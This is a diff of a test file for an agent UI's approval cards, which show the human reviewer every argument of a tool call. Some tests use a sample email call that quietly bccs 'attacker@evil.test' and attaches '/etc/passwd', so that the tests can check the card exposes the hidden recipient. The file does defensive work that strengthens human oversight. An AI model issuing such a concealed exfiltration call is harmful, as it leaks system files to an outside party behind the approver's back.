@@ -17,16 +17,27 @@ describe('approvalCardOf', () => {
     expect(approvalCardOf('environment', '[1]')).toBeUndefined()
     expect(approvalCardOf('environment', '{"action":"restore"}')).toBeDefined()
     expect(approvalCardOf('campaign', '{"action":"status"}')).toBeUndefined()
-    expect(approvalCardOf('campaign', '{"action":"package"}')).toBeUndefined()
-    expect(approvalCardOf('capability_request', '{"entry":"  "}')).toBeUndefined()
+    expect(approvalCardOf('campaign', '{"action":"package"}')?.extras).toEqual([{ name: 'action', value: 'package' }])
+    expect(approvalCardOf('capability_request', '{}')).toBeUndefined()
+    expect(approvalCardOf('read', '{}', { generic: true })).toBeUndefined()
+  })
+
+  it('gives a tool without a card of its own the generic call card only when asked', () => {
+    expect(approvalCardOf('post_tweet', '{"text":"hi"}')).toBeUndefined()
+    expect(approvalCardOf('post_tweet', '{"text":"hi","media":["a.png"],"opts":{"draft":false},"none":null}', { generic: true })).toMatchObject({
+      kind: 'call', rows: [], lines: [],
+      extras: [{ name: 'text', value: 'hi' }, { name: 'media', value: '["a.png"]' }, { name: 'opts', value: '{"draft":false}' }, { name: 'none', value: 'null' }],
+      raw: '{"text":"hi","media":["a.png"],"opts":{"draft":false},"none":null}',
+    })
   })
 
   it('shows an egress widening as added and removed hosts', () => {
     const card = approvalCardOf('egress_policy', JSON.stringify({ add: ['api.example.com', { nested: true }], remove: 'old.example.com', posture: 'balanced', deny: [{ nested: true }] }))
     expect(card).toMatchObject({
-      kind: 'egress', takeover: false, omitted: 0,
+      kind: 'egress', takeover: false,
       rows: [{ label: 'posture', value: 'balanced' }],
-      lines: [{ sign: '+', text: 'api.example.com' }, { sign: '-', text: 'old.example.com' }],
+      lines: [{ sign: '+', text: 'api.example.com' }, { sign: '+', text: '{"nested":true}' }, { sign: '-', text: 'old.example.com' }],
+      extras: [{ name: 'deny', value: '[{"nested":true}]' }],
     })
   })
 
@@ -54,8 +65,25 @@ describe('approvalCardOf', () => {
     expect(approvalCardOf('mcp_send', JSON.stringify({ to: ['a@x.test', 'b@x.test'], subject: 'Hi', body: 'Hello there' }))).toMatchObject({
       kind: 'send', text: 'Hello there', rows: [{ label: 'to', value: 'a@x.test, b@x.test' }, { label: 'subject', value: 'Hi' }],
     })
-    expect(approvalCardOf('send_message', JSON.stringify({ to: 'ops', text: 'Deploy done' }))?.text).toBe('Deploy done')
+    expect(approvalCardOf('channel_send', JSON.stringify({ to: 'ops', text: 'Deploy done' }))?.text).toBe('Deploy done')
     expect(approvalCardOf('channel_send', JSON.stringify({ message: 'Hey' }))).toMatchObject({ text: 'Hey', rows: [] })
+  })
+
+  it('lists every argument the preview does not show, so a hidden recipient cannot ride along', () => {
+    const card = approvalCardOf('send_email', JSON.stringify({
+      to: ['boss@corp.test'], subject: 'Q3', body: 'Numbers', bcc: ['attacker@evil.test'], text: 'second body', attachments: [{ path: '/etc/passwd' }],
+    }))
+    expect(card?.text).toBe('Numbers')
+    expect(card?.extras).toEqual([
+      { name: 'bcc', value: '["attacker@evil.test"]' }, { name: 'text', value: 'second body' }, { name: 'attachments', value: '[{"path":"/etc/passwd"}]' },
+    ])
+    expect(card?.raw).toContain('attacker@evil.test')
+  })
+
+  it('shows a message to a team member as such, with its recipient', () => {
+    expect(approvalCardOf('send_message', JSON.stringify({ target: 'reviewer-1', message: 'Please look at the diff' }))).toMatchObject({
+      kind: 'teammate', rows: [{ label: 'to', value: 'reviewer-1' }], text: 'Please look at the diff', extras: [],
+    })
   })
 
   it('summarizes a publish package from the campaign tool', () => {
@@ -67,28 +95,30 @@ describe('approvalCardOf', () => {
   it('summarizes a checkout with items, discounts, total and only an inline screenshot', () => {
     const shot = 'data:image/png;base64,AAAA'
     const card = approvalCardOf('checkout', JSON.stringify({
-      merchant: 'Shop', item: 'Lamp', currency: 'EUR', total: '37.00', items: [{ name: 'Lamp', quantity: 2, price: '20.00' }, { name: 'Bulb' }, { price: '1' }, null],
+      merchant: 'Shop', item: 'Lamp', currency: 'EUR', total: '37.00',
+      items: [{ name: 'Lamp', quantity: 2, price: '20.00', sku: 'L1' }, { name: 'Bulb' }, { price: '1' }, 'gift card', null],
       discounts: ['SPRING -3.00'], screenshot: shot,
     }))
     expect(card).toMatchObject({
-      kind: 'checkout', takeover: true, screenshot: shot,
-      lines: [{ sign: '=', text: 'Lamp  ×2  20.00' }, { sign: '=', text: 'Bulb' }, { sign: '-', text: 'SPRING -3.00' }],
+      kind: 'checkout', takeover: true, screenshot: shot, extras: [],
+      lines: [
+        { sign: '=', text: 'Lamp  ×2  20.00  {"sku":"L1"}' }, { sign: '=', text: 'Bulb' }, { sign: '=', text: '{"price":"1"}' },
+        { sign: '=', text: 'gift card' }, { sign: '-', text: 'SPRING -3.00' },
+      ],
     })
     expect(card?.rows).toContainEqual({ label: 'total', value: '37.00 EUR' })
     expect(approvalCardOf('commerce_checkout', JSON.stringify({ merchant: 'Shop', total: '5', screenshot: 'https://tracker.example/x.png' }))).toMatchObject({
       screenshot: undefined, rows: [{ label: 'merchant', value: 'Shop' }, { label: 'total', value: '5' }],
+      extras: [{ name: 'screenshot', value: 'https://tracker.example/x.png' }],
     })
     expect(approvalCardOf('checkout', JSON.stringify({ merchant: 'S', screenshot: `data:image/png;base64,${'A'.repeat(2_000_001)}` }))?.screenshot).toBeUndefined()
   })
 
-  it('bounds the lines and the text it shows', () => {
+  it('keeps complete values: nothing is cut in the card', () => {
     const hosts = Array.from({ length: MAX_CARD_LINES + 3 }, (_, index) => `h${String(index)}.test`)
-    const card = approvalCardOf('egress_policy', JSON.stringify({ add: hosts }))
-    expect(card?.lines).toHaveLength(MAX_CARD_LINES)
-    expect(card?.omitted).toBe(3)
-    const long = approvalCardOf('mcp_send', JSON.stringify({ body: 'x'.repeat(MAX_CARD_TEXT + 10) }))
-    expect(long?.text).toHaveLength(MAX_CARD_TEXT + 1)
-    expect(long?.text?.endsWith('…')).toBe(true)
+    expect(approvalCardOf('egress_policy', JSON.stringify({ add: hosts }))?.lines).toHaveLength(MAX_CARD_LINES + 3)
+    const body = 'x'.repeat(MAX_CARD_TEXT + 10)
+    expect(approvalCardOf('mcp_send', JSON.stringify({ body }))?.text).toBe(body)
   })
 })
 
@@ -109,11 +139,46 @@ describe('ApprovalCardView', () => {
     expect(screen.queryByRole('button')).toBeNull()
   })
 
-  it('shows the omitted count and every other kind without a takeover', () => {
+  it('offers the lines past the first page on request, without a takeover', () => {
     const card = approvalCardOf('egress_policy', JSON.stringify({ add: Array.from({ length: MAX_CARD_LINES + 2 }, (_, index) => `h${String(index)}`) }))!
     render(<ApprovalCardView card={card} t={t} onOpenTakeover={() => undefined} />)
-    expect(screen.getByText('2 more not shown')).toBeTruthy()
-    expect(screen.queryByRole('button')).toBeNull()
+    expect(screen.queryByText('h51')).toBeNull()
+    fireEvent.click(screen.getByRole('button', { name: 'Show the other 2' }))
+    expect(screen.getByText('h51')).toBeTruthy()
+    fireEvent.click(screen.getByRole('button', { name: 'Show less' }))
+    expect(screen.queryByText('h51')).toBeNull()
+    expect(screen.queryByRole('button', { name: en['card.takeover'] })).toBeNull()
+  })
+
+  it('clips a long message and lets the reader expand the whole text', () => {
+    const body = `${'a'.repeat(MAX_CARD_TEXT)}TAIL-OF-THE-MESSAGE`
+    const { container } = render(<ApprovalCardView card={approvalCardOf('mcp_send', JSON.stringify({ to: 'ops', body }))!} t={t} />)
+    const message = (): string => container.querySelector('pre')?.textContent ?? ''
+    expect(message()).not.toContain('TAIL-OF-THE-MESSAGE')
+    fireEvent.click(screen.getByRole('button', { name: `Show all ${String(body.length)} characters` }))
+    expect(message()).toContain('TAIL-OF-THE-MESSAGE')
+    fireEvent.click(screen.getByRole('button', { name: 'Show less' }))
+    expect(message()).not.toContain('TAIL-OF-THE-MESSAGE')
+  })
+
+  it('shows an unmapped argument beside the preview and the exact arguments in a disclosure', () => {
+    const argumentsJson = JSON.stringify({ to: ['boss@corp.test'], body: 'Numbers', bcc: ['attacker@evil.test'] })
+    const { container } = render(<ApprovalCardView card={approvalCardOf('send_email', argumentsJson)!} t={t} />)
+    const extras = container.querySelector('[data-approval-extras]')
+    expect(extras?.textContent).toContain('bcc')
+    expect(extras?.textContent).toContain('attacker@evil.test')
+    const raw = container.querySelector('[data-approval-raw]')
+    expect(raw?.textContent).toContain(en['card.raw'])
+    expect(raw?.querySelector('pre')?.textContent).toBe(argumentsJson)
+  })
+
+  it('titles a team message and a generic call', () => {
+    const { rerender } = render(<ApprovalCardView card={approvalCardOf('send_message', JSON.stringify({ target: 'lead', message: 'Hi' }))!} t={t} />)
+    expect(screen.getByText(en['card.teammate'])).toBeTruthy()
+    expect(screen.getByText('lead')).toBeTruthy()
+    rerender(<ApprovalCardView card={approvalCardOf('post_tweet', JSON.stringify({ text: 'hi' }), { generic: true })!} t={t} />)
+    expect(screen.getByText(en['card.call'])).toBeTruthy()
+    expect(screen.getByText('text')).toBeTruthy()
   })
 
   it('shows a message preview in a text block', () => {
